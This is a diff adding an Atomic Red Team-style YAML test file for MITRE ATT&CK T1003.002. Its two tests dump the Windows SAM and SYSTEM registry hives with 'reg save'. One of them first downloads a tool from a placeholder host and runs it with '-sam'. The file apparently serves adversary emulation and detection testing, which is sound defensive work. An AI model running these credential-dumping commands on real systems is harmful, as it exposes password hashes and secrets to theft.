@@ -1,0 +1,51 @@
+attack_technique: T1003.002
+display_name: 'OS Credential Dumping: Security Account Manager'
+atomic_tests:
+- name: Registry dump of SAM, creds, and secrets
+  auto_generated_guid: 5c2571d0-1572-416d-9676-812e64ca9f44
+  description: 'Local SAM (SAM & System), cached credentials (System & Security) and
+    LSA secrets (System & Security)
+
+    can be enumerated via three registry keys.
+
+    '
+  supported_platforms:
+  - windows
+  executor:
+    name: command_prompt
+    elevation_required: true
+    command: 'reg save HKLM\sam %temp%\sam
+
+      reg save HKLM\system %temp%\system
+
+      '
+    cleanup_command: 'del %temp%\sam >nul 2> nul
+
+      del %temp%\system >nul 2> nul
+
+      '
+- name: Dump SAM with a downloaded tool
+  auto_generated_guid: 00000000-0000-4000-8000-000000000016
+  description: Fixture test that downloads a tool like many ART tests do.
+  supported_platforms:
+  - windows
+  - iaas:aws
+  input_arguments:
+    tool_path:
+      description: Where the tool goes
+      type: Path
+      default: PathToAtomicsFolder\..\ExternalPayloads\tool.exe
+    verbose:
+      description: Verbose output
+      type: bool
+      default: true
+  dependency_executor_name: powershell
+  dependencies:
+  - description: Tool must exist
+    prereq_command: if (Test-Path "#{tool_path}") { exit 0 } else { exit 1 }
+    get_prereq_command: Invoke-WebRequest https://example.invalid/tool.exe -OutFile
+      "#{tool_path}"
+  executor:
+    name: powershell
+    elevation_required: true
+    command: '& "#{tool_path}" -sam'
